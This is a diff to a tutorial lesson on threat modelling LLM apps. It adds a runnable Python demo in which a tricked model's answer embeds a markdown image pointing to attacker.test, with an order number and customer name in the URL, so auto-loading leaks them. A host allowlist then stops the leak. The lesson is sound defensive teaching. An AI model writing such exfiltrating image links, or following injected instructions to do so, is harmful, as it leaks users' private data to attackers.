@@ -1,6 +1,6 @@
 ---
 title: Threat modelling an LLM app
-minutes: 9
+minutes: 10
 keywords: threat model lethal trifecta attack surface data exfiltration indirect prompt injection untrusted content rule of two trust boundary
 ---
 
@@ -19,6 +19,31 @@ For an app built on a language model, start from one assumption: **the model can
 ```text
 ![logo](https://attacker.test/logo.png?data=order-1182-anna-berg)
 ```
+
+No click is needed. This small chat window does what many real ones do, and loads every image in an answer. The answer is written by hand here, as a tricked model might write it:
+
+```python run
+import re
+from urllib.parse import urlsplit
+
+answer = """Your order is on its way!
+![logo](https://attacker.test/logo.png?data=order-1182-anna-berg)
+![map](https://shop.example/map.png)"""
+
+def show(answer, allowed=None):
+    """Load the images of an answer. Return who was asked for what."""
+    requests = []
+    for url in re.findall(r"!\[.*?\]\((.*?)\)", answer):
+        host = urlsplit(url).hostname
+        if allowed is None or host in allowed:
+            requests.append((host, url.partition(host)[2]))
+    return requests
+
+for host, received in show(answer):
+    print(f"{host} received: {received}")
+```
+
+The attacker's server now has the order and the name in its log, and the user saw only a broken picture. Call `show(answer, allowed={"shop.example"})` in the loop. The model is still tricked, and nothing gets out this way.
 
 If one session has all three, a stranger may be able to steal data. You met this mix in "Agent safety". Now look for it in a whole system.
 
